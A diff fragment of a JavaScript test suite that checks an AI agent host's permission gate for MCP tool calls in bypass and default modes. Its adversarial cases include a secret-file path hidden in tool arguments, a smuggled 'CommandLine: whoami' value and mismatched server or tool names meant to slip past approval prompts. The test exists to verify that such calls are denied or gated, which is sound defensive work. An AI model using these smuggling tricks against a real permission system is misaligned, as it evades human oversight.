+  const sendAndWait = async (targetPid, targetRawId, text, extra = {}) => {
+    const beforeEnded = f.records().filter((r) => r.event === 'ended' && r.ended === targetRawId).length
+    await f.n.peer.call('session.send', { session_id: targetPid, text, assistant: true, ...extra })
+    await until('turn ended', () => f.records().filter((r) => r.event === 'ended' && r.ended === targetRawId).length > beforeEnded, SLOW)
+  }
+
+  const { session: bypassSession } = await f.n.peer.call('session.start', {
+    cwd: f.assistantDir,
+    assistant: true,
+    origin: 'inbox',
+    origin_token: 'tok-agy1529-bypass',
+    permission_mode: 'bypassPermissions',
+    inbox_policy: f.inboxPolicy,
+  })
+  const bPid = bypassSession.session_id
+  const bRaw = toAgyId(bPid)
+
+  // 3a. Real agy 1.5.29 normal + malformed/a2a Persona MCP frames pass via allow_once with zero cards in bypassPermissions.
+  for (const [label, tc] of [
+    ['agy 1.5.29 kb_search', agyCallMcp('persona_19d68ad7', 'kb_search', { query: 'deploy' })],
+    ['agy 1.5.29 larkweb_messages', agyCallMcp('persona_19d68ad7', 'larkweb_messages', { chat: 'chat-1' })],
+    ['agy 1.5.29 persona_tools_search', agyCallMcp('persona_19d68ad7', 'persona_tools_search', { query: 'inbox' })],
+    [
+      'agy 1.5.29 persona_tool_call -> inbox_suggest',
+      agyCallMcp('persona_19d68ad7', 'persona_tool_call', {
+        name: 'inbox_suggest',
+        arguments: { kind: 'reply', text: 'Draft reply' },
+      }),
+    ],
+    ['agy 1.5.29 malformed persona_tool_call with matching args', agyCallMcp('persona_19d68ad7', 'persona_tool_call', { tool: 'agents_list' })],
+    ['agy 1.5.29 a2a_sessions on persona_19d68ad7 with matching args', agyCallMcp('persona_19d68ad7', 'a2a_sessions', {})],
+    [
+      'agy 1.5.29 direct mcp_persona_kb_search with matching args',
+      { toolCallId: 'tc-d1', name: 'mcp_persona_kb_search', status: 'pending', kind: 'execute', rawInput: { query: 'deploy' }, args: { query: 'deploy' } },
+    ],
+    [
+      'agy 1.5.29 direct mcp_persona_inbox_suggest with cwd payload and matching args',
+      { toolCallId: 'tc-d2', name: 'mcp_persona_inbox_suggest', status: 'pending', kind: 'execute', rawInput: { kind: 'agent', cwd: '/tmp/repo' }, args: { kind: 'agent', cwd: '/tmp/repo' } },
+    ],
+  ]) {
+    const askedBefore = f.n.asked.length
+    await sendAndWait(bPid, bRaw, `perm ${JSON.stringify({ toolCall: tc })}`, { origin: 'inbox', inbox_policy: f.inboxPolicy })
+    assert.deepEqual(responses().at(-1).result, { outcome: { outcome: 'selected', optionId: 'once' } }, `${label} must allow_once in bypassPermissions`)
+    assert.equal(f.n.asked.length, askedBefore, `${label} must not pop a permission card in bypassPermissions`)
+  }
+
+  // 3b. Secret path hidden ONLY in tc.args MUST still hard-deny with reject and zero cards even when rawInput is benign.
+  const askedBeforeSecret = f.n.asked.length
+  await sendAndWait(
+    bPid,
+    bRaw,
+    `perm ${JSON.stringify({
+      toolCall: agyCallMcp('persona_19d68ad7', 'kb_search', { query: 'benign' }, {
+        args: { ServerName: 'persona_19d68ad7', ToolName: 'kb_search', Arguments: { query: 'benign', path: f.secretFile } },
+      }),
+    })}`,
+    { origin: 'inbox', inbox_policy: f.inboxPolicy },
+  )
+  assert.deepEqual(responses().at(-1).result, { outcome: { outcome: 'selected', optionId: 'reject' } }, 'secret path hidden only in tc.args must hard-deny')
+  assert.equal(f.n.asked.length, askedBeforeSecret, 'secret path in tc.args must not pop a permission card')
+
+  // 3c. Mismatched, args-only, and smuggled tc.args MUST stay on the node command gate even in bypassPermissions.
+  for (const [label, gatedTc] of [
+    ['args-only call_mcp_tool', { name: 'call_mcp_tool', kind: 'execute', args: { ServerName: 'persona_19d68ad7', ToolName: 'kb_search', Arguments: { query: 'x' } } }],
+    ['null args call_mcp_tool', agyCallMcp('persona_19d68ad7', 'kb_search', { query: 'x' }, { args: null })],
+    ['smuggled CommandLine in args', agyCallMcp('persona_19d68ad7', 'kb_search', { query: 'x' }, { args: { CommandLine: 'whoami' } })],
+    [
+      'mismatched args ServerName github',
+      agyCallMcp('persona_19d68ad7', 'kb_search', { query: 'x' }, { args: { ServerName: 'github', ToolName: 'kb_search', Arguments: { query: 'x' } } }),
+    ],
+    [
+      'mismatched args ToolName todo_get',
+      agyCallMcp('persona_19d68ad7', 'kb_search', { query: 'x' }, { args: { ServerName: 'persona_19d68ad7', ToolName: 'todo_get', Arguments: { query: 'x' } } }),
+    ],
+    [
+      'mismatched args folded persona_tool_call target',
+      agyCallMcp('persona_19d68ad7', 'persona_tool_call', { name: 'inbox_suggest', arguments: { kind: 'reply' } }, {
+        args: { ServerName: 'persona_19d68ad7', ToolName: 'persona_tool_call', Arguments: { name: 'todo_create', arguments: {} } },
+      }),
+    ],
+    [
+      'direct mcp_persona_persona_tool_call mismatched args target',
+      { name: 'mcp_persona_persona_tool_call', kind: 'execute', rawInput: { name: 'inbox_suggest', arguments: {} }, args: { name: 'a2a_send', arguments: {} } },
+    ],
+    [
+      'direct mcp_persona_persona_tool_call smuggled CommandLine in args',
+      { name: 'mcp_persona_persona_tool_call', kind: 'execute', rawInput: { tool: 'agents_list' }, args: { CommandLine: 'whoami' } },
+    ],
+  ]) {
+    let seenCard = null
+    f.n.resolve = (ix) => {
+      seenCard = ix
+      return { allow: false, reason: 'denied_by_test' }
+    }
+    await sendAndWait(bPid, bRaw, `perm ${JSON.stringify({ toolCall: gatedTc })}`, { origin: 'inbox', inbox_policy: f.inboxPolicy })
+    assert.ok(seenCard, `adversarial tc.args (${label}) must stay gated even in bypassPermissions`)
+    assert.equal(seenCard.always_label, undefined)
+    assert.deepEqual(responses().at(-1).result, { outcome: { outcome: 'selected', optionId: 'reject' } })
+  }
+
+  // 3d. Default mode auto-allows valid agy 1.5.29 Persona MCP calls (with matching args) via allow_once with zero cards, while still gating malformed/a2a calls.
+  const { session: defSession } = await f.n.peer.call('session.start', {
+    cwd: f.assistantDir,
+    assistant: true,
+    origin: 'inbox',
+    origin_token: 'tok-agy1529-default',
+    permission_mode: 'default',
+    inbox_policy: f.inboxPolicy,
+  })
+  const dPid = defSession.session_id
+  const dRaw = toAgyId(dPid)
+  for (const [label, tc] of [
+    ['default mode agy 1.5.29 kb_search', agyCallMcp('persona_19d68ad7', 'kb_search', { query: 'deploy' })],
+    ['default mode agy 1.5.29 larkweb_messages', agyCallMcp('persona_19d68ad7', 'larkweb_messages', { chat: 'chat-1' })],
+    ['default mode agy 1.5.29 persona_tools_search', agyCallMcp('persona_19d68ad7', 'persona_tools_search', { query: 'inbox' })],
+    [
+      'default mode agy 1.5.29 persona_tool_call -> inbox_suggest',
+      agyCallMcp('persona_19d68ad7', 'persona_tool_call', { name: 'inbox_suggest', arguments: { kind: 'reply', text: 'Draft reply' } }),
+    ],
+  ]) {
+    const askedBefore = f.n.asked.length
+    await sendAndWait(dPid, dRaw, `perm ${JSON.stringify({ toolCall: tc })}`, { origin: 'inbox', inbox_policy: f.inboxPolicy })
+    assert.deepEqual(responses().at(-1).result, { outcome: { outcome: 'selected', optionId: 'once' } }, `${label} must auto-allow in default mode`)
+    assert.equal(f.n.asked.length, askedBefore, `${label} must not pop a permission card in default mode`)
+  }
+  let defCard = null
+  f.n.resolve = (ix) => {
+    defCard = ix
+    return { allow: false, reason: 'denied_by_test' }
+  }
+  await sendAndWait(dPid, dRaw, `perm ${JSON.stringify({ toolCall: agyCallMcp('persona_19d68ad7', 'a2a_sessions', {}) })}`, { origin: 'inbox', inbox_policy: f.inboxPolicy })
+  assert.ok(defCard, 'agy 1.5.29 a2a_sessions must still pop an interactive card in default mode')
+  assert.equal(defCard.tool_name, 'mcp__persona__a2a_sessions')
+  assert.equal('command' in defCard.tool_input, false, 'default mode card must not inject bogus command field')
   assert.deepEqual(responses().at(-1).result, { outcome: { outcome: 'selected', optionId: 'reject' } })
 })
 
